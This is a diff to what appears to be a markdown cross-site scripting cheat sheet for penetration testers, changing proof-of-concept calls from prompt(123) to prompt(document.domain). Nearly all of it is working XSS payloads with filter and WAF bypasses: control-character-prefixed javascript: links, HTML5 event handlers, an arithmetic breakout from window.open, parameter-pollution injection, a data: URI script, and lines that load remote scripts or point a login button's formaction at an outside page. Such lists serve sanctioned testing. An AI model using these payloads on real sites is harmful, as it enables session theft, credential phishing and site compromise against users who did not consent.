@@ -28,7 +28,7 @@ on/onclick=alert(document.domain)
 ## Able to inject script, iframe, anchor but something is parsing your input?
 %0A,%1A,%0B,%1B,%0C,%1C,%0D,%1D,%0E,%1E,%0F,%1F may be able to help you
 ```html
-http://yourhost/blah?Parameter="><a href="%0F%1Fjavascript:prompt(123)">asdf
+http://yourhost/blah?Parameter="><a href="%0F%1Fjavascript:prompt(document.domain)">asdf
 http://yourhost/blah?Parameter="><iframe src="%0F%1Fhttps://www.aswsec.com/"></iframe>
 http://yourhost/blah?Parameter="><script src="%0B%1Fhttps://www.aswsec.com/pen-test/simple.js"></script>
 ```
@@ -46,11 +46,11 @@ If you just need to break out for Proof of Concept and can't use a > to close yo
 ```
 WAF got you down? There are a ton of bypasses, look at HTML5 for more ideas also (Just remember IE vs Firefox and HTML5 support.
 ```html
-<body onpageshow="prompt(123)">
+<body onpageshow="prompt(document.domain)">
 <details open ontoggle="prompt('xss via toggle')">Toggle Me For More prompts</details>
 <details/open/ontoggle="alert`1`">
-<video onmouseenter=prompt(123)>
-<video onwheel=prompt(123)>
+<video onmouseenter=prompt(document.domain)>
+<video onwheel=prompt(document.domain)>
 <math><maction actiontype="statusline" 
 xlink:href="http://www.aswsec.com/pen-test/x.svg">CLICKME<mtext></mtext></maction>
 <button/formaction=https://www.aswsec.com/pen-test/validateLogin.html>Login<!--
@@ -122,30 +122,30 @@ If + ; [space] all get encoded to %2b %3b and %20 (also + may also may render as
 
 The odd failure identified was I could break out of window.open with ') but all the usual ; + use cases ended up encoded.
 
-If you use Arithmetic, you can ')/alert(123)// and that will execute the XSS. Notice the .com')/alert(123)//
+If you use Arithmetic, you can ')/alert(document.domain)// and that will execute the XSS. Notice the .com')/alert(document.domain)//
 
 The first / is division and the // comments out the rest of the data in onClick.
 
 ```html
-<a href="javascript:{}" onClick="window.open('https://www.aswsec.com')/alert(123)//&amp;OLDURL', 'stuff', 
+<a href="javascript:{}" onClick="window.open('https://www.aswsec.com')/alert(document.domain)//&amp;OLDURL', 'stuff', 
 'width=860,height=500,location=0;0,toolbar=no,menubar=no,scrollbars=yes,resizable=yes')">preview</a>
 ```
 
 ```html
-a'*prompt(123)*'
+a'*prompt(document.domain)*'
 <script>
-var a = 'a'*prompt(123)*'a';
-var b = "a"*prompt(456)*"a";
+var a = 'a'*prompt(document.domain)*'a';
+var b = "a"*prompt(document.domain)*"a";
 </script>
 ```
 
 ## Using the same Parameter To inject XSS and bypass protections
 ```
-http://yourtarget/whatever?a=<a%20&a=%20onclick=prompt(123)%20&a=%20>adsf
+http://yourtarget/whatever?a=<a%20&a=%20onclick=prompt(document.domain)%20&a=%20>adsf
 ```
 That would render potentially
 ```html
-<a , onclick=prompt(123) , >asdf
+<a , onclick=prompt(document.domain) , >asdf
 ```
 ## Event Handlers You Should Investigate to bypass WAF
 
@@ -154,7 +154,7 @@ https://www.w3.org/TR/html52/single-page.html
 ## When you can't use spaces
 
 ```html
-<details/open/ontoggle=prompt(123)>
+<details/open/ontoggle=prompt(document.domain)>
 ```
 ## When the text is forced UPPERCASE
 
@@ -165,7 +165,7 @@ https://www.w3.org/TR/html52/single-page.html
 ## Just for fun and potentially useful in CORS payloads
 
 ```html
-<a/href="data:text/html;charset=utf-8,<script>alert(123)</script>">Just Interesting</a>
+<a/href="data:text/html;charset=utf-8,<script>alert(document.domain)</script>">Just Interesting</a>
 ```
 ## Internet Explorer can be your friend
 
